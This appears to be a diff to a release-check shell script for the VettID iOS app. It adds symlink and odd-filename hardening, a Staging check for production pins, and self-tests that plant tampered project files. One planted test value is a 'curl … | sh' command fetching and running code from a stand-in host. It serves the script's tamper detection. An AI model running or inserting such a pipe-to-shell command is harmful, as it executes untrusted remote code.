@@ -47,6 +47,9 @@
 #                                         always runs; kept for the callers)
 #   scripts/release-check.sh --release-log-gate <VettID.app>
 #                                         that gate alone, on a built app
+#   scripts/release-check.sh --no-production-pins <VettID.app>
+#                                         the mirror check alone, on a built Staging app (a Staging archive of
+#                                         scripts/testflight-archive.sh goes through it before it is kept)
 set -euo pipefail
 
 # The repository root, whatever the caller's directory is (Xcode runs the build phase in the project directory).
@@ -76,60 +79,104 @@ PINNED_FROM_SERIAL=1
 STAGING_ROOT_SHA256=44deb991d4bbf2150751ccee235d9810bce4434383c26d8898c1bcadbace6ed8
 STAGING_HOST=rekor.sigstage.dev
 
-# files_with_sha256 <app> <sha256>: the app's regular files (relative paths) whose sha256 it is. Fails, printing why, when the
-# app cannot be enumerated or a file cannot be read: "could not look" is a failure, never "found nothing".
-files_with_sha256() {
-  local app=$1 hash=$2 listing errf
-  errf=$(mktemp)
-  if ! listing=$(find "${app}" -type f -exec shasum -a 256 {} + 2>"${errf}"); then
-    echo "could not hash every file of ${app}: $(head -n 1 "${errf}")" >&2
-    rm -f "${errf}"
-    return 1
-  fi
-  rm -f "${errf}"
-  awk -v h="${hash}" -v root="${app}/" '$1 == h { sub(/^[^ ]+  /, ""); sub("^" root, ""); print }' <<<"${listing}"
+# show_name <relative path>: the path as one line of text. A name that holds a newline or a backslash (a file may) is shown with
+# those written as \n and \\, so that every name stays one line and none is mistaken for two.
+show_name() {
+  local name=$1
+  name=${name//\\/\\\\}
+  printf '%s\n' "${name//$'\n'/\\n}"
 }
 
-# files_naming <app> <text>: the app's files (relative paths) that contain the bytes [text]. grep's status 1 is "none"; any
-# other failure (2: an unreadable file or directory) fails with the reason.
+# files_with_sha256 <app> <sha256>: the app's regular files (relative paths, through show_name) whose sha256 it is. Fails,
+# printing why, when the app cannot be enumerated or a file cannot be read: "could not look" is a failure, never "found
+# nothing". The names come from the file system, never from a tool's printed output (shasum writes a backslash or a newline
+# in a name as an escape, which would hide the file).
+files_with_sha256() {
+  local app=$1 hash=$2
+  python3 -I - "${app}" "${hash}" <<'PY'
+import hashlib, os, stat, sys
+app, want = sys.argv[1], sys.argv[2]
+def fail(err):
+    sys.stderr.write("could not hash every file of %s: %s\n" % (app, err))
+    sys.exit(1)
+def walk_error(e):
+    fail(e)
+for top, dirs, files in os.walk(app, onerror=walk_error, followlinks=False):
+    for name in files:
+        path = os.path.join(top, name)
+        try:
+            if not stat.S_ISREG(os.lstat(path).st_mode):
+                continue
+            h = hashlib.sha256()
+            with open(path, "rb") as f:
+                for chunk in iter(lambda: f.read(1 << 20), b""):
+                    h.update(chunk)
+        except OSError as e:
+            fail(e)
+        if h.hexdigest() == want:
+            rel = os.path.relpath(path, app).replace("\\", "\\\\").replace("\n", "\\n")
+            sys.stdout.write(rel + "\n")
+PY
+}
+
+# files_naming <app> <text>: the app's files (relative paths, through show_name) that contain the bytes [text]. grep's status 1
+# is "none"; any other failure (2: an unreadable file or directory) fails with the reason.
 files_naming() {
-  local app=$1 text=$2 listing errf rc=0
+  local app=$1 text=$2 listing errf line rc=0
   errf=$(mktemp)
-  listing=$(grep -rlaF -- "${text}" "${app}" 2>"${errf}") || rc=$?
+  listing=$(mktemp)
+  grep -rlaF --null -- "${text}" "${app}" 2>"${errf}" >"${listing}" || rc=$?
   if [[ ${rc} -gt 1 ]]; then
     echo "could not search every file of ${app}: $(head -n 1 "${errf}")" >&2
-    rm -f "${errf}"
+    rm -f "${errf}" "${listing}"
     return 1
   fi
-  rm -f "${errf}"
-  [[ -z "${listing}" ]] || sed "s#^${app}/##" <<<"${listing}"
+  while IFS= read -r -d '' line; do show_name "${line#"${app}/"}"; done <"${listing}"
+  rm -f "${errf}" "${listing}"
 }
 
-# dirs_named <app> <name>: the app's directories of that name; fails when the app cannot be enumerated.
-dirs_named() {
-  local app=$1 name=$2 listing errf
+# entries_named <app> <name>: the app's entries of that name of any type (a symbolic link named so counts), through show_name;
+# fails when the app cannot be enumerated.
+entries_named() {
+  local app=$1 name=$2 listing errf line
   errf=$(mktemp)
-  if ! listing=$(find "${app}" -type d -name "${name}" 2>"${errf}"); then
+  listing=$(mktemp)
+  if ! find "${app}" -name "${name}" -print0 2>"${errf}" >"${listing}"; then
     echo "could not enumerate ${app}: $(head -n 1 "${errf}")" >&2
-    rm -f "${errf}"
+    rm -f "${errf}" "${listing}"
     return 1
   fi
-  rm -f "${errf}"
-  [[ -z "${listing}" ]] || sed "s#^${app}/##" <<<"${listing}"
+  while IFS= read -r -d '' line; do show_name "${line#"${app}/"}"; done <"${listing}"
+  rm -f "${errf}" "${listing}"
+}
+
+# require_app_dir <app>: the app path is a real directory, never a symbolic link (a link could point at a good app now and
+# at another later, and find would not descend into it) and never a file.
+require_app_dir() {
+  local app=$1
+  if [[ -L "${app}" ]]; then
+    echo "${app}: the app path is a symbolic link, expected the app folder itself" >&2
+    return 1
+  fi
+  if [[ ! -d "${app}" ]]; then
+    echo "${app}: the app path is not a directory" >&2
+    return 1
+  fi
 }
 
 # check_no_production_pins <app>: a Staging (or Debug) app carries no production pins: no file whose sha256 is the production
-# root's, and no releaselog-pins-production folder (VAULT-RELEASES §7.1, IOS-PLAN §4.22: each build carries its own
-# environment's root only). The root's hash is PINNED_ROOT_SHA256 unless [ROOT_HASH_OVERRIDE] names another (the self-test).
+# root's, and no entry named releaselog-pins-production of any type, a symbolic link included (VAULT-RELEASES §7.1, IOS-PLAN
+# §4.22: each build carries its own environment's root only). The root's hash is PINNED_ROOT_SHA256, or the optional second argument when given (the self-test's).
 check_no_production_pins() {
   local app=$1 hash=${2:-${PINNED_ROOT_SHA256}} problems=() f out
+  require_app_dir "${app}" || return 1
   if out=$(files_with_sha256 "${app}" "${hash}" 2>&1); then
     while IFS= read -r f; do [[ -z "${f}" ]] || problems+=("a production release log root is in the app (sha256 ${hash:0:8}…): ${f}"); done <<<"${out}"
   else
     problems+=("${out}")
   fi
-  if out=$(dirs_named "${app}" "${PINS_DIR}" 2>&1); then
-    while IFS= read -r f; do [[ -z "${f}" ]] || problems+=("the app holds a ${PINS_DIR} folder: ${f}"); done <<<"${out}"
+  if out=$(entries_named "${app}" "${PINS_DIR}" 2>&1); then
+    while IFS= read -r f; do [[ -z "${f}" ]] || problems+=("the app holds a ${PINS_DIR} entry: ${f}"); done <<<"${out}"
   else
     problems+=("${out}")
   fi
@@ -153,21 +200,48 @@ check_no_production_pins() {
 # python3 (it also runs in the VettID target's build phase).
 check_release_log_pinned() {
   local app=$1 staging_hash=${2:-${STAGING_ROOT_SHA256}} state problems=() pins_dir copies
+  require_app_dir "${app}" || return 1
   pins_dir="${app}/${PINS_DIR}"
-  if copies=$(dirs_named "${app}" "${PINS_DIR}" 2>&1); then
-    copies=$(grep -c . <<<"${copies}" || true)
+  # Every entry of that name, of any type (a symbolic link named so is one too), anywhere in the app.
+  # Exactly one, and it is the top-level one this check reads (a missing one is reported below).
+  local found
+  if found=$(entries_named "${app}" "${PINS_DIR}" 2>&1); then
+    copies=$(grep -c . <<<"${found}" || true)
+    if [[ "${copies}" -gt 1 ]]; then
+      problems+=("${copies} ${PINS_DIR} folders in the app, expected one at its top level")
+    elif [[ "${copies}" -eq 1 && "${found}" != "${PINS_DIR}" ]]; then
+      problems+=("the one ${PINS_DIR} entry in the app is at ${found}, expected at its top level")
+    fi
   else
-    problems+=("${copies}")
-    copies=0
+    problems+=("${found}")
   fi
-  [[ "${copies}" -le 1 ]] || problems+=("${copies} ${PINS_DIR} folders in the app, expected one at its top level")
   local root="${pins_dir}/trusted_root.json" pins="${pins_dir}/pins.json"
-  if [[ ! -d "${pins_dir}" ]]; then
+  # The pins folder, and the two files in it, are real (never symbolic links, which could point at the right bytes elsewhere
+  # now and at others later); only a real file is read.
+  local pins_link=0 root_ok=0 pins_ok=0
+  if [[ -L "${pins_dir}" ]]; then
+    pins_link=1
+    problems+=("${PINS_DIR} is a symbolic link, expected a real folder")
+  elif [[ ! -d "${pins_dir}" ]]; then
     problems+=("the app holds no ${PINS_DIR} folder at its top level")
   fi
-  if [[ ! -f "${root}" ]]; then
-    problems+=("the production TrustedRoot (${PINS_DIR}/trusted_root.json) is not bundled")
-  else
+  if [[ ${pins_link} -eq 0 ]]; then
+    if [[ -L "${root}" ]]; then
+      problems+=("${PINS_DIR}/trusted_root.json is a symbolic link, expected a regular file")
+    elif [[ ! -f "${root}" ]]; then
+      problems+=("the production TrustedRoot (${PINS_DIR}/trusted_root.json) is not bundled")
+    else
+      root_ok=1
+    fi
+    if [[ -L "${pins}" ]]; then
+      problems+=("${PINS_DIR}/pins.json is a symbolic link, expected a regular file")
+    elif [[ ! -f "${pins}" ]]; then
+      problems+=("the production pins (${PINS_DIR}/pins.json) are not bundled")
+    else
+      pins_ok=1
+    fi
+  fi
+  if [[ ${root_ok} -eq 1 ]]; then
     local sum
     sum=$(shasum -a 256 "${root}" | cut -d' ' -f1)
     [[ "${sum}" == "${PINNED_ROOT_SHA256}" ]] || problems+=("the bundled TrustedRoot has sha256 ${sum}, expected ${PINNED_ROOT_SHA256}")
@@ -179,9 +253,7 @@ check_release_log_pinned() {
     done
     [[ ${found} -eq 1 ]] || problems+=("the bundled TrustedRoot lists no tlog with baseUrl https://${PINNED_HOST}")
   fi
-  if [[ ! -f "${pins}" ]]; then
-    problems+=("the production pins (${PINS_DIR}/pins.json) are not bundled")
-  else
+  if [[ ${pins_ok} -eq 1 ]]; then
     local msg
     if ! msg=$(python3 -I - "${pins}" "${PINNED_CHANNEL}" "${PINNED_HOST}" "${PINNED_FROM_SERIAL}" 2>&1 <<'PY'
 import json, sys
@@ -259,6 +331,12 @@ if [[ "${1:-}" == "--release-log-gate" ]]; then
   exit
 fi
 
+if [[ "${1:-}" == "--no-production-pins" ]]; then
+  [[ -n "${2:-}" ]] || { echo "usage: $0 --no-production-pins <VettID.app>" >&2; exit 2; }
+  check_no_production_pins "$2"
+  exit
+fi
+
 cd "$(dirname "$0")/.."
 
 OUT=build/release-check
@@ -268,7 +346,7 @@ case "${1:-}" in
   --self-test) SELF_TEST=1 ;;
   --ship) SHIP=1 ;;
   "") ;;
-  *) echo "usage: $0 [--self-test | --ship | --release-log-gate <VettID.app>]" >&2; exit 2 ;;
+  *) echo "usage: $0 [--self-test | --ship | --release-log-gate <VettID.app> | --no-production-pins <VettID.app>]" >&2; exit 2 ;;
 esac
 
 # Strings no Release or Staging app may contain.
@@ -558,11 +636,25 @@ APP_PRODUCTS="VettIDCrypto VettIDAttestation VettIDRelay VettIDAltChan VettIDVau
 VettIDNotify VettIDUI VettIDOnboarding VettIDSettings VettIDShell VettIDConnections VettIDMessages VettIDApprovals
 VettIDNotifications VettIDHistory VettIDItems VettIDVotes VettIDDevices VettIDCalls VettIDCallsUI VettIDCallsWebRTC"
 
+# The whole body of the VettID target's "Release log gate" build phase, exactly as project.yml's postBuildScripts holds it
+# (xcodegen writes it to the project file with a final newline; the self-test requires the real project file to match).
+GATE_SCRIPT=$(cat <<'GATE'
+if [ "${ACTION}" = install ] && [ "${CONFIGURATION}" = Release ]; then
+  if ! gate=$("${SRCROOT}/scripts/release-check.sh" --release-log-gate "${TARGET_BUILD_DIR}/${WRAPPER_NAME}" 2>&1); then
+    echo "error: no Release archive without the production release log pins (IOS-PLAN §4.22, VAULT-RELEASES §7.1 step 2)"
+    echo "${gate}" | sed 's/^/error: /'
+    exit 1
+  fi
+fi
+GATE
+)
+
 # The VettID app target (whatever the scheme) links exactly APP_PRODUCTS (each product id resolved to its productName)
-# and compiles no file of AppDevStack/, read from the project file: its package products and its Sources phase.
+# and compiles no file of AppDevStack/, read from the project file: its package products and its Sources phase. Its one script
+# phase, "Release log gate", has exactly the body of GATE_SCRIPT (no other command before, after or inside it).
 check_app_target() {
   local pbxproj=$1
-  python3 - "${pbxproj}" AppDevStack "${APP_PRODUCTS}" <<'PY'
+  python3 -I - "${pbxproj}" AppDevStack "${APP_PRODUCTS}" "${GATE_SCRIPT}" <<'PY'
 import os, re, sys
 text = open(sys.argv[1]).read()
 devstack = {f for f in os.listdir(sys.argv[2]) if f.endswith(".swift")}
@@ -578,17 +670,54 @@ def product(pid):
     d = re.search(r"\n\t\t" + pid + r" /\* .*? \*/ = \{\n\t\t\tisa = XCSwiftPackageProductDependency;(.*?)\n\t\t\};", text, re.S)
     n = re.search(r"\n\t\t\tproductName = \"?([^\";]+)\"?;", d.group(1)) if d else None
     return n.group(1) if n else "<unresolved " + pid + ">"
+# The gate phase's whole object, exactly as xcodegen writes it (everything after the id and name line; {script} is the
+# script as the project file's string literal holds it). Every key counts: a different shell, a missing alwaysOutOfDate, a
+# phase that runs only in deployment post-processing, or an input or output path would each change what runs and when.
+EXPECTED_PHASE = (
+    "\n\t\t\tisa = PBXShellScriptBuildPhase;"
+    "\n\t\t\talwaysOutOfDate = 1;"
+    "\n\t\t\tbuildActionMask = 2147483647;"
+    "\n\t\t\tfiles = (\n\t\t\t);"
+    "\n\t\t\tinputFileListPaths = (\n\t\t\t);"
+    "\n\t\t\tinputPaths = (\n\t\t\t\t\"$(SRCROOT)/scripts/release-check.sh\","
+    "\n\t\t\t\t\"$(TARGET_BUILD_DIR)/$(INFOPLIST_PATH)\",\n\t\t\t);"
+    "\n\t\t\tname = \"Release log gate\";"
+    "\n\t\t\toutputFileListPaths = (\n\t\t\t);"
+    "\n\t\t\toutputPaths = (\n\t\t\t);"
+    "\n\t\t\trunOnlyForDeploymentPostprocessing = 0;"
+    "\n\t\t\tshellPath = /bin/sh;"
+    "\n\t\t\tshellScript = \"{script}\";"
+)
+ESCAPES = {"n": "\n", "t": "\t", '"': '"', "\\": "\\"}
+def decode(literal):
+    def one(e):
+        if e.group(1) not in ESCAPES:
+            sys.exit("the gate phase's shellScript holds the escape \\" + e.group(1) + ", which the check does not read")
+        return ESCAPES[e.group(1)]
+    return re.sub(r"\\(.)", one, literal, flags=re.S)
+def encode(script):
+    return script.replace("\\", "\\\\").replace('"', '\\"').replace("\n", "\\n").replace("\t", "\\t")
 scripts = []
+gate_id = None
 for pid, name in listed("buildPhases", target):
     d = re.search(r"\n\t\t" + pid + r" /\* .*? \*/ = \{\n\t\t\tisa = (\w+);", text)
     if d and d.group(1) == "PBXShellScriptBuildPhase":
         scripts.append(name)
+        gate_id = pid
         body = re.search(r"\n\t\t" + pid + r" /\* .*? \*/ = \{(.*?)\n\t\t\};", text, re.S).group(1)
-        script = re.search(r"\n\t\t\tshellScript = (.*);(?:\n|$)", body)
-        if not script or "scripts/release-check.sh" not in script.group(1) or "--release-log-gate" not in script.group(1):
-            sys.exit("the VettID target's script phase '" + name + "' does not run scripts/release-check.sh --release-log-gate")
+        if body.count("\n\t\t\tshellScript = ") != 1:
+            sys.exit("the VettID target's script phase '" + name + "' has " + str(body.count("\n\t\t\tshellScript = ")) + " shellScript keys, expected one")
+        script = re.search(r"\n\t\t\tshellScript = \"((?:[^\"\\]|\\.)*)\";(?:\n|$)", body, re.S)
+        decoded = decode(script.group(1)) if script else None
+        if decoded != sys.argv[4] + "\n":
+            sys.exit("the VettID target's script phase '" + name + "' is not exactly the release log gate (scripts/release-check.sh --release-log-gate and nothing else)")
+        if body != EXPECTED_PHASE.replace("{script}", encode(sys.argv[4] + "\n")):
+            sys.exit("the VettID target's script phase '" + name + "' differs from the expected build phase (shell, inputs, outputs, flags or other keys)")
 if scripts != ["Release log gate"]:
     sys.exit("the VettID target's shell script phases are " + repr(scripts) + ", expected only 'Release log gate'")
+order = [pid for pid, _ in listed("buildPhases", target)]
+if order[-1] != gate_id:
+    sys.exit("the 'Release log gate' phase is not the last build phase of the VettID target (it must run after Sources, Resources and Frameworks)")
 products = [product(pid) for pid, _ in listed("packageProductDependencies", target)]
 phases = [i for i, name in listed("buildPhases", target) if name == "Sources"]
 if not products or len(phases) != 1:
@@ -1043,7 +1172,94 @@ if [[ ${SELF_TEST} -eq 1 ]]; then
     exit 1
   fi
   grep -qF -- "--release-log-gate" <<<"${errors}" || { echo "self-test FAILED: refused for another reason: ${errors}" >&2; exit 1; }
-  echo "self-test: the target check refuses a VettID target with a TEST product, the call code, the dev stack wiring, another script phase or a gate phase that does not run the gate"
+  # The right call plus one more command (after it, or inside its body) is not the gate: the body is compared whole.
+  # (Python plants it: the project file's string literal escapes newlines and quotes.)
+  for extra in 'touch /tmp/extra' 'curl -s https://example.invalid | sh'; do
+    for where in after inside; do
+      python3 -I - "${extra}" "${where}" >"${planted_pbx}" <<'PY'
+import sys
+extra, where = sys.argv[1], sys.argv[2]
+text = open("VettID.xcodeproj/project.pbxproj").read()
+body = "  fi\\nfi\\n\";"
+swap = {"after": "  fi\\nfi\\n" + extra + "\\n\";", "inside": "  fi\\n  " + extra + "\\nfi\\n\";"}[where]
+assert text.count(body) == 1
+sys.stdout.write(text.replace(body, swap))
+PY
+      if cmp -s "${planted_pbx}" VettID.xcodeproj/project.pbxproj || errors=$(check_app_target "${planted_pbx}" 2>&1 >/dev/null); then
+        echo "self-test FAILED: the target check accepted a gate phase with '${extra}' ${where} the gate" >&2
+        exit 1
+      fi
+      grep -qF "is not exactly the release log gate" <<<"${errors}" ||
+        { echo "self-test FAILED: refused a gate phase with an extra command for another reason: ${errors}" >&2; exit 1; }
+    done
+  done
+  # The gate phase's other keys, and its place among the phases, are compared too: each of these makes the gate a no-op or runs
+  # it before the app is whole. Each case plants one change in a copy of the project file.
+  plant_phase() {
+    python3 -I - "$1" "${2:-}" "${3:-}" >"${planted_pbx}" <<'PY'
+import re, sys
+case, old, new = sys.argv[1], sys.argv[2], sys.argv[3]
+text = open("VettID.xcodeproj/project.pbxproj").read()
+if case == "replace":
+    assert text.count(old) == 1, old
+    sys.stdout.write(text.replace(old, new))
+elif case in ("before-resources", "before-sources"):
+    gate = re.search(r"\n\t\t\t\t\w+ /\* Release log gate \*/,", text)
+    name = "Resources" if case == "before-resources" else "Sources"
+    # The nearest such entry above the gate's: the same target's build phases.
+    anchor = [a for a in re.finditer(r"\n\t\t\t\t\w+ /\* " + name + r" \*/,", text) if a.start() < gate.start()][-1]
+    sys.stdout.write(text[:anchor.start()] + gate.group(0) + text[anchor.start():gate.start()] + text[gate.end():])
+PY
+  }
+  expect_phase_refused() {
+    local label=$1 want=$2
+    if cmp -s "${planted_pbx}" VettID.xcodeproj/project.pbxproj || errors=$(check_app_target "${planted_pbx}" 2>&1 >/dev/null); then
+      echo "self-test FAILED: the target check accepted a gate phase with ${label}" >&2
+      exit 1
+    fi
+    grep -qF -- "${want}" <<<"${errors}" ||
+      { echo "self-test FAILED: refused a gate phase with ${label} for another reason: ${errors}" >&2; exit 1; }
+  }
+  plant_phase replace 'shellPath = /bin/sh;' 'shellPath = /usr/bin/true;'
+  expect_phase_refused "another shellPath" "differs from the expected build phase"
+  plant_phase replace $'\t\t\talwaysOutOfDate = 1;\n' ''
+  expect_phase_refused "alwaysOutOfDate removed" "differs from the expected build phase"
+  plant_phase replace 'runOnlyForDeploymentPostprocessing = 0;
+			shellPath' 'runOnlyForDeploymentPostprocessing = 1;
+			shellPath'
+  expect_phase_refused "runOnlyForDeploymentPostprocessing = 1" "differs from the expected build phase"
+  plant_phase replace '				"$(TARGET_BUILD_DIR)/$(INFOPLIST_PATH)",
+			);
+			name = "Release log gate";' '				"$(TARGET_BUILD_DIR)/$(INFOPLIST_PATH)",
+				"$(SRCROOT)/extra",
+			);
+			name = "Release log gate";'
+  expect_phase_refused "an input path added" "differs from the expected build phase"
+  plant_phase replace '			outputPaths = (
+			);
+			runOnly' '			outputPaths = (
+				"$(DERIVED_FILE_DIR)/gate",
+			);
+			runOnly'
+  expect_phase_refused "an output path added" "differs from the expected build phase"
+  plant_phase before-resources
+  expect_phase_refused "the phase moved before Resources" "not the last build phase"
+  plant_phase before-sources
+  expect_phase_refused "the phase moved before Sources" "not the last build phase"
+  # The script is decoded strictly: an escape other than \n, \t, \" and \\ is refused, not mapped to the bare character, and the
+  # phase holds one shellScript key.
+  for esc in 'r' 'a'; do
+    plant_phase replace 'echo \"error: no Release' "echo \\${esc}\\\"error: no Release"
+    expect_phase_refused "the escape \\${esc} in its script" "which the check does not read"
+  done
+  plant_phase replace '			shellPath = /bin/sh;
+' '			shellPath = /bin/sh;
+			shellScript = "true";
+'
+  expect_phase_refused "a second shellScript key" "2 shellScript keys, expected one"
+  check_app_target VettID.xcodeproj/project.pbxproj >/dev/null ||
+    { echo "self-test FAILED: the target check refused the real project file" >&2; exit 1; }
+  echo "self-test: the target check refuses a VettID target with a TEST product, the call code, the dev stack wiring, another script phase, a gate phase that does not run the gate or one with an extra command"
   # A required string removed (renamed in place, same length) from a copy of each app must fail the check.
   unplant() {
     local config=$1 checker=$2 required=$3
@@ -1400,6 +1616,15 @@ PY
   gate_case fail "trusted_root.json) is not bundled" "a Release app whose bundled root was removed (marker pinned)" 'rm "${gate_pins}/trusted_root.json"'
   gate_case fail "pins.json) are not bundled" "a Release app whose bundled pins were removed (marker pinned)" 'rm "${gate_pins}/pins.json"'
   gate_case fail "holds no releaselog-pins-production folder" "a Release app without the pins folder (marker pinned)" 'rm -rf "${gate_pins}"'
+  # Symbolic links to the right bytes elsewhere (outside the app) are refused too: the folder, and each of the two files.
+  link_target="${OUT}/planted/pins-elsewhere"
+  gate_case fail "is a symbolic link" "a Release app whose pins folder is a symbolic link to the right bytes" \
+    'rm -rf "${link_target}" && cp -R "${gate_pins}" "${link_target}" && rm -rf "${gate_pins}" && ln -s "$(cd "${link_target}" && pwd)" "${gate_pins}"'
+  gate_case fail "releaselog-pins-production/trusted_root.json is a symbolic link" "a Release app whose trusted_root.json is a symbolic link to the right bytes" \
+    'rm -rf "${link_target}" && mkdir -p "${link_target}" && cp "${gate_pins}/trusted_root.json" "${link_target}/" && ln -sf "$(cd "${link_target}" && pwd)/trusted_root.json" "${gate_pins}/trusted_root.json"'
+  gate_case fail "releaselog-pins-production/pins.json is a symbolic link" "a Release app whose pins.json is a symbolic link to the right bytes" \
+    'rm -rf "${link_target}" && mkdir -p "${link_target}" && cp "${gate_pins}/pins.json" "${link_target}/" && ln -sf "$(cd "${link_target}" && pwd)/pins.json" "${gate_pins}/pins.json"'
+  rm -rf "${link_target}"
   gate_case fail "has sha256" "a Release app whose root is another file" 'cp "${staging_root}" "${gate_pins}/trusted_root.json"'
   gate_case fail "has sha256" "a Release app whose root has one byte changed" 'printf " " >>"${gate_pins}/trusted_root.json"'
   gate_case fail "has sha256" "a Release app whose root has a character changed (same size, same log)" \
@@ -1415,6 +1640,8 @@ PY
   gate_case fail "a staging TrustedRoot is in the Release app" "a Release app with a staging root planted in it" 'cp "${staging_root}" "${gate_copy}/staging.json"'
   gate_case fail "names sigstage.dev" "a Release app with a staging-like file of another extension (escaped slashes)" \
     'printf "{\"baseUrl\":\"https:\\/\\/rekor.sigstage.dev\"}\n" >"${gate_copy}/staging.txt"'
+  gate_case fail "names sigstage.dev" "a Release app with a staging-like file named like an echo option" \
+    'printf "https://rekor.sigstage.dev\n" >"${gate_copy}/-n"'
   gate_case fail "does not hold the pinned root sha256" "a Release app whose executable lacks the pinned hash" \
     'python3 -I -c "import sys; p=sys.argv[1]; b=open(p,\"rb\").read(); k=sys.argv[2].encode(); assert k in b; open(p,\"wb\").write(b.replace(k, b\"0\"*len(k)))" "${gate_copy}/VettID" "${PINNED_ROOT_SHA256}"'
   gate_case fail "does not name releaselog-pins-production" "a Release app whose executable lacks the pins path" \
@@ -1422,6 +1649,8 @@ PY
   gate_case fail "2 releaselog-pins-production folders" "a Release app with a second pins folder" \
     'cp -R "${gate_pins}" "${gate_copy}/Frameworks/releaselog-pins-production"'
   gate_case fail "holds no releaselog-pins-production folder at its top level" "a Release app whose only pins folder is not at the top level" \
+    'mkdir "${gate_copy}/Frameworks/nested" && mv "${gate_pins}" "${gate_copy}/Frameworks/nested/"'
+  gate_case fail "is at Frameworks/nested/releaselog-pins-production, expected at its top level" "a Release app whose only pins folder is nested" \
     'mkdir "${gate_copy}/Frameworks/nested" && mv "${gate_pins}" "${gate_copy}/Frameworks/nested/"'
   gate_case fail "VettIDEnvironment is 'staging', expected production" "a Release app that says it is staging" \
     '/usr/libexec/PlistBuddy -c "Set :VettIDEnvironment staging" "${gate_copy}/Info.plist"'
@@ -1456,6 +1685,25 @@ PY
     exit 1
   fi
   grep -qF "(sha256): staging.bin" <<<"${errors}" || { echo "self-test FAILED: refused without naming the hash match: ${errors}" >&2; exit 1; }
+  # The same scan, for files whose names shasum's printed output would escape (a backslash, a newline).
+  rm -f "${gate_copy}/staging.bin"
+  odd_names=('back\slash.bin')
+  odd_shown=('back\\slash.bin')
+  if printf x >"${gate_copy}/probe"$'\n'"name" 2>/dev/null; then
+    rm -f "${gate_copy}/probe"$'\n'"name"
+    odd_names+=("new"$'\n'"line.bin")
+    odd_shown+=('new\nline.bin')
+  fi
+  for ((n = 0; n < ${#odd_names[@]}; n++)); do
+    printf 'synthetic bytes standing for the staging root\n' >"${gate_copy}/${odd_names[n]}"
+    if errors=$(check_release_log_pinned "${gate_copy}" "${synthetic_hash}" 2>&1 >/dev/null); then
+      echo "self-test FAILED: the release log gate accepted the staging root's hash under the name ${odd_shown[n]}" >&2
+      exit 1
+    fi
+    grep -qF -- "(sha256): ${odd_shown[n]}" <<<"${errors}" ||
+      { echo "self-test FAILED: refused the staging root named ${odd_shown[n]} without naming it: ${errors}" >&2; exit 1; }
+    rm "${gate_copy}/${odd_names[n]}"
+  done
   # The mirror check: a Staging app holding the production root (by hash, under any name) or the pins folder is refused.
   check_no_production_pins "$(app_of Staging)" >/dev/null ||
     { echo "self-test FAILED: the production pins check refused the Staging app" >&2; exit 1; }
@@ -1471,13 +1719,128 @@ PY
   fi
   grep -qF "other.bin" <<<"${errors}" || { echo "self-test FAILED: refused without naming the root: ${errors}" >&2; exit 1; }
   rm "${gate_copy}/other.bin"
+  # The same root under names that shasum's printed output writes as escapes (a backslash, a newline): still found, and named
+  # as one line each.
+  odd_names=('back\slash.bin')
+  odd_shown=('back\\slash.bin')
+  if printf x >"${gate_copy}/probe"$'\n'"name" 2>/dev/null; then
+    rm -f "${gate_copy}/probe"$'\n'"name"
+    odd_names+=("new"$'\n'"line.bin")
+    odd_shown+=('new\nline.bin')
+  fi
+  for ((n = 0; n < ${#odd_names[@]}; n++)); do
+    cp "$(app_of Release)/releaselog-pins-production/trusted_root.json" "${gate_copy}/${odd_names[n]}"
+    if errors=$(check_no_production_pins "${gate_copy}" 2>&1 >/dev/null); then
+      echo "self-test FAILED: the production pins check accepted a Staging app holding the production root under the name ${odd_shown[n]}" >&2
+      exit 1
+    fi
+    grep -qF -- "${odd_shown[n]}" <<<"${errors}" ||
+      { echo "self-test FAILED: refused the root named ${odd_shown[n]} without naming it: ${errors}" >&2; exit 1; }
+    rm "${gate_copy}/${odd_names[n]}"
+  done
   mkdir "${gate_copy}/${PINS_DIR}"
   if errors=$(check_no_production_pins "${gate_copy}" 2>&1 >/dev/null); then
     echo "self-test FAILED: the production pins check accepted a Staging app with the pins folder" >&2
     exit 1
   fi
-  grep -qF "holds a ${PINS_DIR} folder" <<<"${errors}" || { echo "self-test FAILED: refused without naming the folder: ${errors}" >&2; exit 1; }
+  grep -qF "holds a ${PINS_DIR} entry" <<<"${errors}" || { echo "self-test FAILED: refused without naming the folder: ${errors}" >&2; exit 1; }
+  # A symbolic link of that name, to a folder of another name, is refused too.
+  mv "${gate_copy}/${PINS_DIR}" "${gate_copy}/other-pins"
+  ln -s other-pins "${gate_copy}/${PINS_DIR}"
+  if errors=$(check_no_production_pins "${gate_copy}" 2>&1 >/dev/null); then
+    echo "self-test FAILED: the production pins check accepted a Staging app with a symbolic link named ${PINS_DIR}" >&2
+    exit 1
+  fi
+  grep -qF "holds a ${PINS_DIR} entry" <<<"${errors}" || { echo "self-test FAILED: refused the link without naming it: ${errors}" >&2; exit 1; }
+  # The app path itself: a symbolic link to a good app, or a file, is refused by both modes, which the real apps pass.
+  app_link="${OUT}/planted/app-link"
+  for mode_app in "--release-log-gate Release" "--no-production-pins Staging"; do
+    mode=${mode_app% *}
+    good="$(pwd)/$(app_of "${mode_app#* }")"
+    scripts/release-check.sh "${mode}" "${good}" >/dev/null ||
+      { echo "self-test FAILED: ${mode} refused the real ${mode_app#* } app" >&2; exit 1; }
+    rm -rf "${app_link}"
+    ln -s "${good}" "${app_link}"
+    if errors=$(scripts/release-check.sh "${mode}" "${app_link}" 2>&1 >/dev/null); then
+      echo "self-test FAILED: ${mode} accepted an app path that is a symbolic link to a good app" >&2
+      exit 1
+    fi
+    grep -qF "is a symbolic link" <<<"${errors}" ||
+      { echo "self-test FAILED: ${mode} refused a symbolic link to the app for another reason: ${errors}" >&2; exit 1; }
+    rm -f "${app_link}"
+    printf x >"${app_link}"
+    if errors=$(scripts/release-check.sh "${mode}" "${app_link}" 2>&1 >/dev/null); then
+      echo "self-test FAILED: ${mode} accepted an app path that is a file" >&2
+      exit 1
+    fi
+    grep -qF "is not a directory" <<<"${errors}" ||
+      { echo "self-test FAILED: ${mode} refused a file as the app for another reason: ${errors}" >&2; exit 1; }
+    rm -f "${app_link}"
+  done
   echo "self-test: the staging root hash scan, and the check that a Staging app holds no production pins, refuse what they should"
+  # scripts/testflight-archive.sh Staging runs that mirror check on the archive it made: run whole on this run's Staging archive
+  # (an xcodebuild shim hands it over instead of archiving again, with the build number the script asked for), it keeps the
+  # archive as built, and with a production pins folder planted in it fails naming the folder and removes the archive.
+  tf="${OUT}/planted/testflight-probe"
+  rm -rf "${tf}"
+  mkdir -p "${tf}/bin" "${tf}/out"
+  cat >"${tf}/bin/xcodebuild" <<SHIM
+#!/usr/bin/env bash
+set -euo pipefail
+path= build=
+for arg in "\$@"; do
